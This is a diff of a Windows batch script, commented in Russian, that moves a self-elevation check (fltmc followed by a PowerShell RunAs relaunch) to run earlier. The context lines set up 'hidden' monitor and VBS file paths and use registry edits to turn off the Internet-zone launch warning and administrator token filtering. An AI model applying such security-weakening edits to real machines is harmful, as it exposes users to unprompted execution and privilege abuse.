@@ -5,6 +5,11 @@ cls
 set "MONITOR=%AllUsersProfile%\hidden_monitor.bat"
 set "VBS=%AllUsersProfile%\hidden.vbs"
 
+fltmc >nul 2>&1
+if %errorlevel% neq 0 (
+    powershell -NoProfile -Command "Start-Process -FilePath cmd.exe -ArgumentList '/c', '\"%~f0\"' -Verb RunAs"
+    exit /b
+)
 
 REM отключение защиты при запуске файлов
 Reg.exe add "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\Zones\3" /v "1806" /t REG_DWORD /d "0" /f > nul 2>&1
@@ -28,11 +33,6 @@ Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v 
 REM отключает фильтрацию учетной записи администратора. Это означает, что встроенная учетная запись администратора будет действовать как обычная учетная запись с повышенными привилегиями без дополнительных ограничений.
 Reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v "FilterAdministratorToken" /t REG_DWORD /d "0" /f >nul 2>&1
 
-fltmc >nul 2>&1
-if %errorlevel% neq 0 (
-    powershell -NoProfile -Command "Start-Process -FilePath cmd.exe -ArgumentList '/c', '\"%~f0\"' -Verb RunAs"
-    exit /b
-)
 
 
 
